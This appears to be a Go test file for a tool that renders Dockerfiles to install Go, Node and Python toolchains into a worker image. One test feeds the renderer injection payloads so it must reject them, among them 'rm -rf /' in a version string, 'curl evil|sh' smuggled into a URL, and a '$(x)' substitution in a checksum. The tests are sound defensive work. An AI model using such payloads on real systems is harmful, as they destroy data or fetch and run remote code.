@@ -1,0 +1,270 @@
+// Tests the Dockerfile renderer, the Resolver's dispatch and the image Builder.
+
+package learn
+
+import (
+	"context"
+	"errors"
+	"fmt"
+	"io"
+	"log/slog"
+	"path/filepath"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/TeddyBertrand/Mayfly/internal/learn/source"
+)
+
+const (
+	testBase = "ghcr.io/teddybertrand/mayfly-worker:0.4.2"
+	testSHA  = "7226736c2339719cda28fbf3a54d71aa63bcefe376e98cef00034268dab24840"
+)
+
+// goDownload, nodeDownload and pythonDownload return valid downloads for the renderer tests.
+func goDownload(version string) Download {
+	return Download{Toolchain: Toolchain{toolGo, version, archX64}, URL: source.GoDownloadBase + "go" + version + ".linux-amd64.tar.gz", SHA256: testSHA}
+}
+
+func nodeDownload(version string) Download {
+	return Download{Toolchain: Toolchain{toolNode, version, archX64}, URL: source.NodeDownloadBase + "v" + version + "/node-v" + version + "-linux-x64.tar.gz", SHA256: testSHA}
+}
+
+func pythonDownload(version string) Download {
+	return Download{Toolchain: Toolchain{toolPython, version, archX64}, URL: source.PythonDownloadBase + version + "-1/python-" + version + "-linux-24.04-x64.tar.gz"}
+}
+
+// TestRenderDockerfile checks the layout of the Dockerfile for each tool.
+func TestRenderDockerfile(t *testing.T) {
+	got, err := renderDockerfile(testBase, []Download{pythonDownload("3.12.8"), goDownload("1.27.4"), nodeDownload("24.22.3")})
+	if err != nil {
+		t.Fatalf("renderDockerfile: %v", err)
+	}
+	for _, want := range []string{
+		"FROM " + testBase + "\nUSER root\n",
+		"mkdir -p /opt/hostedtoolcache/go/1.27.4/x64;",
+		"echo \"" + testSHA + "  /tmp/dl.tar.gz\" | sha256sum -c -",
+		"touch /opt/hostedtoolcache/go/1.27.4/x64.complete",
+		"AGENT_TOOLSDIRECTORY=/opt/hostedtoolcache bash ./setup.sh",
+		"USER runner\nLABEL io.mayfly.worker.learned-base=\"" + testBase + "\"",
+		"learned-toolchains=\"Python@3.12.8/x64,go@1.27.4/x64,node@24.22.3/x64\"",
+	} {
+		if !strings.Contains(got, want) {
+			t.Errorf("Dockerfile lacks %q:\n%s", want, got)
+		}
+	}
+}
+
+// TestRenderDockerfileRefusesUnsafeValues checks that nothing a job or a feed controls can reach the shell.
+func TestRenderDockerfileRefusesUnsafeValues(t *testing.T) {
+	bad := map[string]Download{
+		"version with shell":  func() Download { d := goDownload("1.27.4"); d.Version = "1.2.3; rm -rf /"; return d }(),
+		"unknown tool":        func() Download { d := goDownload("1.27.4"); d.Tool = "ruby"; return d }(),
+		"url with quote":      func() Download { d := goDownload("1.27.4"); d.URL += `"; curl evil|sh; "`; return d }(),
+		"url on another host": func() Download { d := goDownload("1.27.4"); d.URL = "https://evil.example/go.tar.gz"; return d }(),
+		"url over http":       func() Download { d := goDownload("1.27.4"); d.URL = "http://go.dev/dl/go.tar.gz"; return d }(),
+		"missing sha":         func() Download { d := goDownload("1.27.4"); d.SHA256 = ""; return d }(),
+		"sha with shell":      func() Download { d := goDownload("1.27.4"); d.SHA256 = testSHA[:60] + "$(x)"; return d }(),
+		"python with sha":     func() Download { d := pythonDownload("3.12.8"); d.SHA256 = testSHA; return d }(),
+		"node url for go":     func() Download { d := goDownload("1.27.4"); d.URL = source.NodeDownloadBase + "x.tar.gz"; return d }(),
+	}
+	for name, d := range bad {
+		if _, err := renderDockerfile(testBase, []Download{d}); err == nil {
+			t.Errorf("%s: renderDockerfile accepted %+v", name, d)
+		}
+	}
+	if _, err := renderDockerfile("base\nRUN evil", nil); err == nil {
+		t.Error("renderDockerfile accepted a base image with a newline")
+	}
+}
+
+// TestImageTag checks the tag is stable for one list and changes with the base, the list or a checksum.
+func TestImageTag(t *testing.T) {
+	a, _ := renderDockerfile(testBase, []Download{goDownload("1.27.4"), nodeDownload("24.22.3")})
+	reordered, _ := renderDockerfile(testBase, []Download{nodeDownload("24.22.3"), goDownload("1.27.4")})
+	if imageTag(testBase, a) != imageTag(testBase, reordered) {
+		t.Error("the order of the list changed the tag")
+	}
+	other, _ := renderDockerfile(testBase, []Download{goDownload("1.27.4")})
+	newBase, _ := renderDockerfile("ghcr.io/teddybertrand/mayfly-worker:0.5.0", []Download{goDownload("1.27.4"), nodeDownload("24.22.3")})
+	changedSHA := nodeDownload("24.22.3")
+	changedSHA.SHA256 = strings.Repeat("a", 64)
+	sha, _ := renderDockerfile(testBase, []Download{goDownload("1.27.4"), changedSHA})
+	seen := map[string]string{imageTag(testBase, a): "list"}
+	for name, df := range map[string]string{"fewer toolchains": other, "new base": newBase, "new checksum": sha} {
+		tag := imageTag(testBase, df)
+		if prev, dup := seen[tag]; dup {
+			t.Errorf("%s has the same tag as %s: %s", name, prev, tag)
+		}
+		seen[tag] = name
+	}
+	if got := imageTag(testBase, a); !strings.HasPrefix(got, "mayfly-worker-learned:0.4.2-") {
+		t.Errorf("tag %q does not start with the base version", got)
+	}
+}
+
+// TestBaseTag covers references without a tag, with a registry port and pinned by digest.
+func TestBaseTag(t *testing.T) {
+	for ref, want := range map[string]string{
+		"mayfly-worker:1.2.3":          "1.2.3",
+		"mayfly-worker":                "latest",
+		"localhost:5000/mayfly-worker": "latest",
+		"localhost:5000/w:9":           "9",
+		"w@sha256:abc":                 "latest",
+	} {
+		if got := baseTag(ref); got != want {
+			t.Errorf("baseTag(%q) = %q, want %q", ref, got, want)
+		}
+	}
+}
+
+// fakeResolver answers from a map keyed by toolchain name.
+type fakeResolver struct {
+	downloads map[string]Download
+	failOn    string
+	calls     int
+}
+
+// Resolve returns the mapped download, ErrNotListed when unmapped, or a network error for failOn.
+func (f *fakeResolver) Resolve(_ context.Context, t Toolchain) (Download, error) {
+	f.calls++
+	if t.String() == f.failOn {
+		return Download{}, errors.New("network down")
+	}
+	d, ok := f.downloads[t.String()]
+	if !ok {
+		return Download{}, fmt.Errorf("resolve %s: %w", t, ErrNotListed)
+	}
+	return d, nil
+}
+
+// fakeImages records builds and remembers which tags exist.
+type fakeImages struct {
+	existing map[string]bool
+	built    []string
+	buildErr error
+}
+
+// ImageExists reports whether tag was built or preset.
+func (f *fakeImages) ImageExists(_ context.Context, tag string) (bool, error) {
+	return f.existing[tag], nil
+}
+
+// BuildImage records the build and marks the tag as existing.
+func (f *fakeImages) BuildImage(_ context.Context, tag string, _ []byte) error {
+	if f.buildErr != nil {
+		return f.buildErr
+	}
+	f.built = append(f.built, tag)
+	f.existing[tag] = true
+	return nil
+}
+
+// newTestBuilder returns a Builder over a store holding ts, with its architecture forced to x64.
+func newTestBuilder(t *testing.T, ts []Toolchain, res Resolution, imgs ImageBuilder) *Builder {
+	t.Helper()
+	store, err := Open(filepath.Join(t.TempDir(), "learned.json"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if _, err := store.Add(ts, time.Now()); err != nil {
+		t.Fatal(err)
+	}
+	b := NewBuilder(store, res, imgs, testBase, slog.New(slog.NewTextHandler(io.Discard, nil)))
+	b.arch = archX64
+	return b
+}
+
+// TestBuilderBuild covers the first build, the repeat that finds the image, and a new toolchain.
+func TestBuilderBuild(t *testing.T) {
+	goTC := Toolchain{toolGo, "1.27.4", archX64}
+	nodeTC := Toolchain{toolNode, "24.22.3", archX64}
+	res := &fakeResolver{downloads: map[string]Download{goTC.String(): goDownload("1.27.4"), nodeTC.String(): nodeDownload("24.22.3")}}
+	imgs := &fakeImages{existing: map[string]bool{}}
+	b := newTestBuilder(t, []Toolchain{goTC}, res, imgs)
+
+	first, err := b.Build(context.Background())
+	if err != nil || first == "" || len(imgs.built) != 1 {
+		t.Fatalf("first Build = %q, %v, builds %v; want one build", first, err, imgs.built)
+	}
+	again, err := b.Build(context.Background())
+	if err != nil || again != first || len(imgs.built) != 1 {
+		t.Fatalf("second Build = %q, %v, builds %v; want the same tag and no new build", again, err, imgs.built)
+	}
+	if _, err := b.store.Add([]Toolchain{nodeTC}, time.Now()); err != nil {
+		t.Fatal(err)
+	}
+	grown, err := b.Build(context.Background())
+	if err != nil || grown == first || len(imgs.built) != 2 {
+		t.Fatalf("Build with a new toolchain = %q, %v, builds %v; want a new tag and build", grown, err, imgs.built)
+	}
+}
+
+// TestBuilderBuildSkipsAndFails covers other architectures, unlisted versions, lookup failures and build failures.
+func TestBuilderBuildSkipsAndFails(t *testing.T) {
+	goTC := Toolchain{toolGo, "1.27.4", archX64}
+	oldTC := Toolchain{toolNode, "20.0.0", archX64}
+	armTC := Toolchain{toolGo, "1.27.4", archARM64}
+	res := &fakeResolver{downloads: map[string]Download{goTC.String(): goDownload("1.27.4")}}
+
+	t.Run("skips unlisted and other architectures", func(t *testing.T) {
+		imgs := &fakeImages{existing: map[string]bool{}}
+		b := newTestBuilder(t, []Toolchain{goTC, oldTC, armTC}, res, imgs)
+		tag, err := b.Build(context.Background())
+		if err != nil || tag == "" || len(imgs.built) != 1 {
+			t.Fatalf("Build = %q, %v, builds %v", tag, err, imgs.built)
+		}
+	})
+	t.Run("nothing installable gives no image", func(t *testing.T) {
+		imgs := &fakeImages{existing: map[string]bool{}}
+		b := newTestBuilder(t, []Toolchain{oldTC}, res, imgs)
+		tag, err := b.Build(context.Background())
+		if err != nil || tag != "" || len(imgs.built) != 0 {
+			t.Fatalf("Build = %q, %v, builds %v; want no tag, no build", tag, err, imgs.built)
+		}
+	})
+	t.Run("a failed lookup aborts the build", func(t *testing.T) {
+		imgs := &fakeImages{existing: map[string]bool{}}
+		b := newTestBuilder(t, []Toolchain{goTC, oldTC}, &fakeResolver{downloads: res.downloads, failOn: oldTC.String()}, imgs)
+		if tag, err := b.Build(context.Background()); err == nil || tag != "" || len(imgs.built) != 0 {
+			t.Fatalf("Build = %q, %v, builds %v; want an error and no build", tag, err, imgs.built)
+		}
+	})
+	t.Run("a failed build is an error", func(t *testing.T) {
+		imgs := &fakeImages{existing: map[string]bool{}, buildErr: errors.New("daemon down")}
+		b := newTestBuilder(t, []Toolchain{goTC}, res, imgs)
+		if tag, err := b.Build(context.Background()); err == nil || tag != "" {
+			t.Fatalf("Build = %q, %v; want an error", tag, err)
+		}
+	})
+}
+
+// fakeSource returns a fixed download or error for any version.
+type fakeSource struct {
+	d   source.Download
+	err error
+}
+
+// Resolve returns the fixed answer.
+func (f fakeSource) Resolve(context.Context, string, string) (source.Download, error) {
+	return f.d, f.err
+}
+
+// TestResolverDispatch checks the Resolver picks the source by tool and keeps ErrNotListed matchable.
+func TestResolverDispatch(t *testing.T) {
+	r := &Resolver{sources: map[string]source.Source{
+		toolGo:   fakeSource{d: source.Download{URL: source.GoDownloadBase + "x.tar.gz", SHA256: testSHA}},
+		toolNode: fakeSource{err: source.ErrNotListed},
+	}}
+	goTC := Toolchain{toolGo, "1.27.4", archX64}
+	d, err := r.Resolve(context.Background(), goTC)
+	if err != nil || d.Toolchain != goTC || d.SHA256 != testSHA {
+		t.Errorf("go = %+v, %v", d, err)
+	}
+	if _, err := r.Resolve(context.Background(), Toolchain{toolNode, "9.9.9", archX64}); !errors.Is(err, ErrNotListed) {
+		t.Errorf("node error = %v, want ErrNotListed", err)
+	}
+	if _, err := r.Resolve(context.Background(), Toolchain{toolPython, "3.12.8", archX64}); err == nil || errors.Is(err, ErrNotListed) {
+		t.Errorf("python error = %v, want an unsupported-tool error", err)
+	}
+}
